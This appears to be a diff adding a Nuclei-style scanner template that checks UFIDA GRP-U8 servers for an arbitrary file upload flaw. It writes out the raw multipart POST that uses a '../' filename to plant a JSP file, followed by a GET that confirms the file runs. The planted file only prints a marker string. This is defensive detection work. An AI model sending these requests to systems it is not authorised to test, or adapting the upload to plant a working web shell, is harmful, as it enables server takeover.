@@ -1,0 +1,65 @@
+id: grp-u8-uploadfiledata
+name: UFIDA GRP-U8 UploadFileData - Arbitrary File Upload
+author: SleepingBag945
+severity: critical
+description: File upload vulnerability in UFIDA U8+ERP customer relationship management software. An attacker can use this vulnerability to gain control of the server.
+tags:
+- yonyou
+- fileupload
+- grp
+- intrusive
+- vuln
+- nuclei
+references:
+- https://mp.weixin.qq.com/s/DZXFxLC7fFKbPUWrdyITag
+info:
+  imported-from: nuclei
+variables:
+  randstr_1: U8hcsW9xmkPTH8je
+  randstr_2: edpsXtFRMmWkjkOK
+requests:
+- raw:
+  - 'POST /UploadFileData?action=upload_file&filename=../U8hcsW9xmkPTH8je.jsp HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: */*
+
+    Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryqoqnjtcw
+
+    Accept-Encoding: gzip
+
+
+    ------WebKitFormBoundaryqoqnjtcw
+
+    Content-Disposition: form-data; name="upload"; filename="emgeyr.jsp"
+
+    Content-Type: application/octet-stream
+
+
+    <% {out.print("edpsXtFRMmWkjkOK");} %>
+
+    ------WebKitFormBoundaryqoqnjtcw
+
+    Content-Disposition: form-data; name="submit"
+
+
+    submit
+
+    ------WebKitFormBoundaryqoqnjtcw--'
+  - 'GET /R9iPortal/U8hcsW9xmkPTH8je.jsp HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept-Encoding: gzip
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code_1 == 200 && contains(body_1,'showSucceedMsg')
+    - status_code_2 == 200 && contains(body_2,'edpsXtFRMmWkjkOK')
